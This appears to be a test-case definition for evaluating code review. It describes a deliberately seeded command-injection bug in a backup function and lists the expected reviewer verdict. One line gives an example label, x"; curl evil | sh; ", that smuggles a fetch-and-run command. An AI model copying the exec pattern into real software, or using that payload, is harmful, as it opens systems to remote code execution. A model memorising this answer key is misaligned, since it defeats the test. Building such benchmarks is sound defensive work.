@@ -1,0 +1,22 @@
+{
+  "version": 1,
+  "id": "injection-shell-backup",
+  "repo": "notes-api",
+  "kind": "defect",
+  "bugClass": "injection",
+  "seeded": "backupData switches from execFile with an argument array to exec with a command string that embeds the label, so a label like x\"; curl evil | sh; \" runs commands. The test uses a plain label.",
+  "issue": {
+    "title": "Name backups",
+    "body": "The admin backup action should accept an optional label typed into the admin form, so backups can be told apart: `notes-<date>-<label>.tgz`. Without a label the name stays `notes-<date>.tgz`."
+  },
+  "pr": {
+    "title": "Optional label for backups",
+    "body": "Closes #1.\n\n`backupData(dataDir, outDir, label)` puts the label in the file name.",
+    "commitMessage": "backupData: optional label"
+  },
+  "expect": {
+    "overall": ["changes", "escalate"],
+    "findings": [{ "area": "security", "categories": ["injection"], "file": "src/backup.js" }],
+    "scanHit": false
+  }
+}
